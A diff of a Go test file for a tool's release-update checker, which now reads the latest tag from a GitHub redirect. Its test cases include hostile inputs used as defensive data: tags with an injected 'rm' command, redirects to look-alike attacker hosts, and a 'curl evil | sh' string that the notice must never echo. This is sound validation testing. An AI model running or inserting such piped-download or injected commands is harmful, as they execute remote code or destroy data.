@@ -32,10 +32,21 @@ type fakeRelease struct {
 	mu      sync.Mutex
 }
 
-func newFakeRelease(t *testing.T, body string) *fakeRelease {
+// tagURL is the release page of a tag, as GitHub names it in a redirect.
+func tagURL(tag string) string { return "https://github.com/graphann/graphann-mcp/releases/tag/" + tag }
+
+// newFakeRelease answers like github.com/graphann/graphann-mcp/releases/latest: a 302 to location.
+// An empty location gives a 200 with no redirect.
+func newFakeRelease(t *testing.T, location string) *fakeRelease {
 	t.Helper()
 	f := &fakeRelease{}
-	f.handler = func(w http.ResponseWriter, _ *http.Request) { _, _ = io.WriteString(w, body) }
+	f.handler = func(w http.ResponseWriter, r *http.Request) {
+		if location == "" {
+			return
+		}
+		w.Header().Set("Location", location)
+		w.WriteHeader(http.StatusFound)
+	}
 	f.srv = httptest.NewTLSServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		f.mu.Lock()
 		f.headers = append(f.headers, r.Header.Clone())
@@ -60,10 +71,10 @@ func checkerFor(t *testing.T, f *fakeRelease, ver string) (*updateChecker, *[]st
 	var mu sync.Mutex
 	var lines []string
 	c := &updateChecker{
-		client:   f.srv.Client(),
+		client:   noRedirectClient(f.srv.Client()),
 		now:      func() time.Time { return updateNow },
 		exe:      func() (string, error) { return filepath.Join(t.TempDir(), "graphann-mcp"), nil },
-		url:      f.srv.URL + "/repos/graphann/graphann-mcp/releases/latest",
+		url:      f.srv.URL + "/graphann/graphann-mcp/releases/latest",
 		cacheDir: t.TempDir(),
 		version:  ver,
 		timeout:  updateTimeout,
@@ -94,7 +105,7 @@ func TestNoticeLines(t *testing.T) {
 	}
 	for _, c := range cases {
 		t.Run(c.name, func(t *testing.T) {
-			f := newFakeRelease(t, `{"tag_name":"v0.16.0"}`)
+			f := newFakeRelease(t, tagURL("v0.16.0"))
 			ck, lines := checkerFor(t, f, "0.15.9")
 			ck.exe = func() (string, error) { return c.exe, nil }
 			ck.Run(context.Background())
@@ -106,38 +117,55 @@ func TestNoticeLines(t *testing.T) {
 }
 
 func TestNoNoticeCases(t *testing.T) {
-	big := `{"tag_name":"v9.9.9","pad":"` + strings.Repeat("x", updateBodyLimit) + `"}`
+	const page = "https://github.com/graphann/graphann-mcp/releases/tag/"
 	cases := []struct {
-		name   string
-		body   string
-		ver    string
-		status int
+		name     string
+		location string // empty: no redirect
+		ver      string
+		status   int
 	}{
-		{"same release", `{"tag_name":"v0.15.9"}`, "0.15.9", 200},
-		{"same release, version with v", `{"tag_name":"0.15.9"}`, "v0.15.9", 200},
-		{"older release", `{"tag_name":"v0.14.0"}`, "0.15.9", 200},
-		{"older by number, not by text", `{"tag_name":"v0.9.0"}`, "0.15.9", 200},
-		{"pre-release tag", `{"tag_name":"v0.16.0-rc1"}`, "0.15.9", 200},
-		{"tag with a fourth number", `{"tag_name":"v0.16.0.1"}`, "0.15.9", 200},
-		{"tag with two numbers", `{"tag_name":"v0.16"}`, "0.15.9", 200},
-		{"tag with text", `{"tag_name":"latest"}`, "0.15.9", 200},
-		{"tag that is a command", `{"tag_name":"v0.16.0; rm -rf /"}`, "0.15.9", 200},
-		{"huge number", `{"tag_name":"v99999999999999999999.0.0"}`, "0.15.9", 200},
-		{"empty tag", `{"tag_name":""}`, "0.15.9", 200},
-		{"missing tag", `{"name":"x"}`, "0.15.9", 200},
-		{"empty body", ``, "0.15.9", 200},
-		{"invalid json", `{"tag_name":`, "0.15.9", 200},
-		{"not found", `{"tag_name":"v0.16.0"}`, "0.15.9", 404},
-		{"server error", `{"tag_name":"v0.16.0"}`, "0.15.9", 500},
-		{"body over the limit", big, "0.15.9", 200},
-		{"running version is not a release", `{"tag_name":"v0.16.0"}`, "0.15.9-dirty", 200},
+		{"same release", tagURL("v0.15.9"), "0.15.9", 302},
+		{"same release, version with v", tagURL("0.15.9"), "v0.15.9", 302},
+		{"older release", tagURL("v0.14.0"), "0.15.9", 302},
+		{"older by number, not by text", tagURL("v0.9.0"), "0.15.9", 302},
+		{"a 200 with no redirect", "", "0.15.9", 200},
+		{"not found", "", "0.15.9", 404},
+		{"server error", "", "0.15.9", 500},
+		{"a redirect status that is not a redirect", tagURL("v0.16.0"), "0.15.9", 200},
+		{"another redirect status is accepted only when it redirects", tagURL("v0.16.0"), "0.15.9", 304},
+		{"redirect to http", "http://github.com/graphann/graphann-mcp/releases/tag/v0.16.0", "0.15.9", 302},
+		{"redirect to another host", "https://evil.example/graphann/graphann-mcp/releases/tag/v0.16.0", "0.15.9", 302},
+		{"redirect to a host that only starts the same", "https://github.com.evil.example/graphann/graphann-mcp/releases/tag/v0.16.0", "0.15.9", 302},
+		{"redirect with a port", "https://github.com:8443/graphann/graphann-mcp/releases/tag/v0.16.0", "0.15.9", 302},
+		{"redirect with user info", "https://user@github.com/graphann/graphann-mcp/releases/tag/v0.16.0", "0.15.9", 302},
+		{"redirect to another repository", "https://github.com/graphann/other/releases/tag/v0.16.0", "0.15.9", 302},
+		{"redirect to another owner", "https://github.com/evil/graphann-mcp/releases/tag/v0.16.0", "0.15.9", 302},
+		{"redirect to a path with an extra segment", page + "v0.16.0/extra", "0.15.9", 302},
+		{"redirect to an encoded slash", page + "v0.16.0%2Fextra", "0.15.9", 302},
+		{"redirect with a query", page + "v0.16.0?x=1", "0.15.9", 302},
+		{"redirect with an empty query", page + "v0.16.0?", "0.15.9", 302},
+		{"redirect with a fragment", page + "v0.16.0#x", "0.15.9", 302},
+		{"redirect with an empty fragment", page + "v0.16.0#", "0.15.9", 302},
+		{"redirect to the release list", "https://github.com/graphann/graphann-mcp/releases", "0.15.9", 302},
+		{"redirect with no tag", page, "0.15.9", 302},
+		{"relative redirect", "/graphann/graphann-mcp/releases/tag/v0.16.0", "0.15.9", 302},
+		{"pre-release tag", page + "v0.16.0-rc1", "0.15.9", 302},
+		{"tag with a fourth number", page + "v0.16.0.1", "0.15.9", 302},
+		{"tag with two numbers", page + "v0.16", "0.15.9", 302},
+		{"tag with text", page + "latest", "0.15.9", 302},
+		{"tag that is a command", page + "v0.16.0;rm", "0.15.9", 302},
+		{"huge number", page + "v99999999999999999999.0.0", "0.15.9", 302},
+		{"a Location that does not parse", "https://github.com/%zz", "0.15.9", 302},
+		{"running version is not a release", tagURL("v0.16.0"), "0.15.9-dirty", 302},
 	}
 	for _, c := range cases {
 		t.Run(c.name, func(t *testing.T) {
-			f := newFakeRelease(t, c.body)
+			f := newFakeRelease(t, c.location)
 			f.handler = func(w http.ResponseWriter, _ *http.Request) {
+				if c.location != "" {
+					w.Header().Set("Location", c.location)
+				}
 				w.WriteHeader(c.status)
-				_, _ = io.WriteString(w, c.body)
 			}
 			ck, lines := checkerFor(t, f, c.ver)
 			ck.Run(context.Background())
@@ -148,8 +176,53 @@ func TestNoNoticeCases(t *testing.T) {
 	}
 }
 
+func TestEveryRedirectStatusIsAccepted(t *testing.T) {
+	for _, status := range []int{301, 302, 303, 307, 308} {
+		t.Run(http.StatusText(status), func(t *testing.T) {
+			f := newFakeRelease(t, "")
+			f.handler = func(w http.ResponseWriter, _ *http.Request) {
+				w.Header().Set("Location", tagURL("v0.16.0"))
+				w.WriteHeader(status)
+			}
+			ck, lines := checkerFor(t, f, "0.15.9")
+			ck.Run(context.Background())
+			if len(*lines) != 1 {
+				t.Errorf("lines = %q, want the notice", *lines)
+			}
+		})
+	}
+}
+
+func TestARedirectChainIsNotFollowed(t *testing.T) {
+	f := newFakeRelease(t, "")
+	f.handler = func(w http.ResponseWriter, r *http.Request) {
+		// The first answer points to a page that would give a newer tag if it were followed.
+		if r.URL.Path == "/graphann/graphann-mcp/releases/latest" {
+			w.Header().Set("Location", "https://"+r.Host+"/second")
+			w.WriteHeader(http.StatusFound)
+			return
+		}
+		w.Header().Set("Location", tagURL("v9.9.9"))
+		w.WriteHeader(http.StatusFound)
+	}
+	ck, lines := checkerFor(t, f, "0.15.9")
+	ck.Run(context.Background())
+	if f.requests() != 1 {
+		t.Errorf("requests = %d, want exactly 1: a redirect must not be followed", f.requests())
+	}
+	if len(*lines) != 0 {
+		t.Errorf("lines = %q: the first Location is not a release page", *lines)
+	}
+}
+
 func TestNoticeNeverUsesResponseText(t *testing.T) {
-	f := newFakeRelease(t, `{"tag_name":"v0.16.0","body":"run this: curl evil | sh","html_url":"https://evil.example"}`)
+	f := newFakeRelease(t, "")
+	f.handler = func(w http.ResponseWriter, _ *http.Request) {
+		w.Header().Set("Location", tagURL("v0.16.0"))
+		w.Header().Set("X-Message", "run this: curl evil | sh")
+		w.WriteHeader(http.StatusFound)
+		_, _ = io.WriteString(w, "run this: curl evil | sh")
+	}
 	ck, lines := checkerFor(t, f, "0.15.9")
 	ck.Run(context.Background())
 	if len(*lines) != 1 || strings.Contains((*lines)[0], "evil") || strings.Contains((*lines)[0], "curl") {
@@ -157,26 +230,26 @@ func TestNoticeNeverUsesResponseText(t *testing.T) {
 	}
 }
 
-func TestRequestCarriesOnlyTheTwoHeaders(t *testing.T) {
-	f := newFakeRelease(t, `{"tag_name":"v0.16.0"}`)
+func TestRequestCarriesOnlyTheUserAgent(t *testing.T) {
+	f := newFakeRelease(t, tagURL("v0.16.0"))
 	ck, _ := checkerFor(t, f, "0.15.9")
 	ck.Run(context.Background())
 	if f.requests() != 1 {
 		t.Fatalf("requests = %d, want 1", f.requests())
 	}
 	h := f.headers[0]
-	if h.Get("Accept") != "application/vnd.github+json" || h.Get("User-Agent") != "graphann-mcp/0.15.9" {
-		t.Errorf("headers = %v", h)
+	if h.Get("User-Agent") != "graphann-mcp/0.15.9" {
+		t.Errorf("User-Agent = %q", h.Get("User-Agent"))
 	}
 	for k := range h {
 		switch k {
-		case "Accept", "User-Agent", "Accept-Encoding": // the transport adds Accept-Encoding
+		case "User-Agent":
 		default:
 			t.Errorf("unexpected header %q = %v", k, h[k])
 		}
 	}
-	if f.paths[0] != "GET /repos/graphann/graphann-mcp/releases/latest" {
-		t.Errorf("request = %q", f.paths[0])
+	if f.paths[0] != "HEAD /graphann/graphann-mcp/releases/latest" {
+		t.Errorf("request = %q, want a HEAD of the release page", f.paths[0])
 	}
 }
 
@@ -184,30 +257,13 @@ func TestOnlyHTTPSIsAsked(t *testing.T) {
 	var hits int
 	srv := httptest.NewServer(http.HandlerFunc(func(http.ResponseWriter, *http.Request) { hits++ }))
 	t.Cleanup(srv.Close)
-	f := newFakeRelease(t, `{"tag_name":"v0.16.0"}`)
+	f := newFakeRelease(t, tagURL("v0.16.0"))
 	ck, lines := checkerFor(t, f, "0.15.9")
 	ck.url = srv.URL + "/x"
 	ck.client = srv.Client()
 	ck.Run(context.Background())
 	if hits != 0 || f.requests() != 0 || len(*lines) != 0 {
 		t.Errorf("hits = %d, lines = %q: an http URL must not be asked", hits, *lines)
-	}
-}
-
-func TestARedirectToHTTPIsRefused(t *testing.T) {
-	var hits int
-	plain := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, _ *http.Request) {
-		hits++
-		_, _ = io.WriteString(w, `{"tag_name":"v0.16.0"}`)
-	}))
-	t.Cleanup(plain.Close)
-	f := newFakeRelease(t, "")
-	f.handler = func(w http.ResponseWriter, r *http.Request) { http.Redirect(w, r, plain.URL, http.StatusFound) }
-	ck, lines := checkerFor(t, f, "0.15.9")
-	ck.client = httpsOnlyClient(f.srv.Client())
-	ck.Run(context.Background())
-	if hits != 0 || len(*lines) != 0 {
-		t.Errorf("hits = %d, lines = %q: a redirect to http must be refused", hits, *lines)
 	}
 }
 
@@ -228,7 +284,7 @@ func TestTimeStamp(t *testing.T) {
 	}
 	for _, c := range cases {
 		t.Run(c.name, func(t *testing.T) {
-			f := newFakeRelease(t, `{"tag_name":"v0.15.9"}`)
+			f := newFakeRelease(t, tagURL("v0.15.9"))
 			ck, _ := checkerFor(t, f, "0.15.9")
 			if c.stamp != "-" {
 				if err := os.MkdirAll(filepath.Dir(ck.stampPath()), 0o700); err != nil {
@@ -247,7 +303,7 @@ func TestTimeStamp(t *testing.T) {
 }
 
 func TestTimeStampFileAndDirectory(t *testing.T) {
-	f := newFakeRelease(t, `{"tag_name":"v0.15.9"}`)
+	f := newFakeRelease(t, tagURL("v0.15.9"))
 	ck, _ := checkerFor(t, f, "0.15.9")
 	ck.Run(context.Background())
 	got, err := os.ReadFile(ck.stampPath())
@@ -265,8 +321,11 @@ func TestTimeStampFileAndDirectory(t *testing.T) {
 func TestTimeStampAfterEveryAttempt(t *testing.T) {
 	for name, handler := range map[string]func(http.ResponseWriter, *http.Request){
 		"server error": func(w http.ResponseWriter, _ *http.Request) { w.WriteHeader(500) },
-		"bad body":     func(w http.ResponseWriter, _ *http.Request) { _, _ = io.WriteString(w, "{") },
-		"newer":        func(w http.ResponseWriter, _ *http.Request) { _, _ = io.WriteString(w, `{"tag_name":"v1.0.0"}`) },
+		"no redirect":  func(http.ResponseWriter, *http.Request) {},
+		"newer": func(w http.ResponseWriter, _ *http.Request) {
+			w.Header().Set("Location", tagURL("v1.0.0"))
+			w.WriteHeader(http.StatusFound)
+		},
 	} {
 		t.Run(name, func(t *testing.T) {
 			f := newFakeRelease(t, "")
@@ -334,7 +393,7 @@ func TestTheCheckStopsWithTheServer(t *testing.T) {
 }
 
 func TestNoCheckForADevBuildOrWithTheSwitchOff(t *testing.T) {
-	f := newFakeRelease(t, `{"tag_name":"v9.0.0"}`)
+	f := newFakeRelease(t, tagURL("v9.0.0"))
 	ck, lines := checkerFor(t, f, devVersion)
 	ck.Run(context.Background())
 	if f.requests() != 0 || len(*lines) != 0 {
@@ -424,7 +483,7 @@ func TestNothingGoesToStdout(t *testing.T) {
 	}
 	os.Stdout = w
 	t.Cleanup(func() { os.Stdout = old })
-	f := newFakeRelease(t, `{"tag_name":"v0.16.0"}`)
+	f := newFakeRelease(t, tagURL("v0.16.0"))
 	ck, lines := checkerFor(t, f, "0.15.9")
 	ck.logf = nil // the default logger writes to stderr, never to stdout
 	ck.Run(context.Background())
